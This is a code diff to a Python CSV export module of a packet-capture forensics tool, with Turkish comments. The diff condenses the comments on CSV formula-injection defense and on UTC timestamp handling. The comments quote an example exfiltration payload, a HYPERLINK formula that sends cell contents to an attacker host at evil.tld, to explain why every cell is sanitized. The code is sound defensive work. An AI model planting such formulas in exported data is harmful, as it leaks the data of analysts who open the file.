@@ -88,23 +88,15 @@ _THREAT_INTEL_HEADER: Final[tuple[str, ...]] = (
 
 _STATISTICS_HEADER: Final[tuple[str, ...]] = ("category", "key", "value")
 
-# GÜVENLİK: CSV formül enjeksiyonu (CWE-1236). Excel/LibreOffice, bir hücrenin
-# içeriği bu karakterlerden biriyle başlıyorsa onu VERİ değil FORMÜL olarak
-# değerlendirir. `csv.writer` bu duruma karşı koruma sağlamaz -- yalnızca
-# tırnaklar, elektronik tablo ise tırnağı ayrıştırma sırasında zaten kaldırır.
+# GÜVENLİK: CSV formül enjeksiyonu (CWE-1236). Excel ve LibreOffice bu karakterlerle başlayan
+# hücreyi FORMÜL sayar; `csv.writer` buna karşı korumaz.
 #
-# Bu çıktıdaki hücrelerin bir kısmı dış kaynaklıdır: `categories` sütunu
-# AlienVault OTX'in pulse etiketlerinden gelir ve bunlar topluluk tarafından
-# yazılan SERBEST METİNDİR. Ücretsiz bir OTX hesabı açan saldırgan, kendi
-# IP'sini içeren bir pulse'a `=HYPERLINK("https://evil.tld/?d="&A1,"Aç")` gibi
-# bir etiket koyup o IP ile trafik üretirse, capture'ı analiz eden kişi CSV'yi
-# Excel'de açtığında formül çalışır: adli tablodaki veri saldırganın sunucusuna
-# sızdırılabilir ya da DDE ile komut çalıştırma istemi gösterilebilir.
+# Hücrelerin bir kısmı dış kaynaklıdır: OTX etiketleri topluluğun yazdığı serbest metindir.
+# Saldırgan kendi IP'sine `=HYPERLINK("https://evil.tld/?d="&A1,"Aç")` etiketi koyup o IP ile
+# trafik üretirse, tabloyu açan kişinin verisi dışarı sızabilir.
 #
-# Sanitizasyon tek tek sütunlara değil, `_write_csv` içinde TÜM hücrelere
-# uygulanır: böylece bugün güvenli olan sütunlar (ör. IP ile başlayan
-# `description`) ileride değişse ya da yeni bir sütun eklense bile koruma
-# kendiliğinden geçerli olur -- güvenlik tesadüfe değil kurguya bağlansın.
+# Koruma sütun sütun değil `_write_csv` içinde BÜTÜN hücrelere uygulanır; yeni bir sütun da
+# kendiliğinden korunur.
 _FORMULA_TRIGGER_PREFIXES: Final[tuple[str, ...]] = ("=", "+", "-", "@", "\t", "\r")
 
 # Tek tırnak öneki elektronik tablolarda "bunu metin olarak ele al" anlamına
@@ -133,19 +125,11 @@ def _defuse_formula(value: Any) -> Any:
 
 
 def _epoch_to_iso(epoch: float | None) -> str:
-    """Epoch zamanı UTC'de, ofset taşıyan ISO 8601 metnine çevirir.
+    """Epoch zamanını UTC'de, ofset taşıyan ISO 8601 metnine çevirir.
 
-    ``None`` ve parser'ın bozuk zaman damgası sentinel'i (``0.0``) boş hücreye
-    çevrilir: 1970-01-01 yazmak, capture'da gerçekten o tarihte bir olay varmış
-    izlenimi verir (bkz. statistics.py'deki aynı gerekçe).
-
-    UTC seçilmesi bilinçlidir: HTML ve PDF raporlar zaman damgalarını UTC
-    olarak basıyor (bkz. presentation._format_timestamp_value). CSV yerel saati
-    kullandığında aynı bulgu iki çıktıda farklı duvar saati gösteriyordu --
-    ofset yazıldığı için belirsizlik yoktu ama iki adli belgeyi yan yana
-    koyan analist için gereksiz bir uyuşmazlıktı. Ayrıca yerel saat, dosyayı
-    ÜRETEN makinenin saat dilimine bağlıdır: aynı capture farklı makinelerde
-    farklı CSV üretirdi.
+    ``None`` ve bozuk zaman damgası (``0.0``) boş hücre olur; 1970-01-01 yazmak kayıtta o tarihte
+    bir olay varmış izlenimi verirdi. HTML ve PDF gibi UTC kullanılır: yerel saat, aynı kayıttan
+    farklı makinelerde farklı CSV üretirdi.
     """
     if not epoch:
         return ""
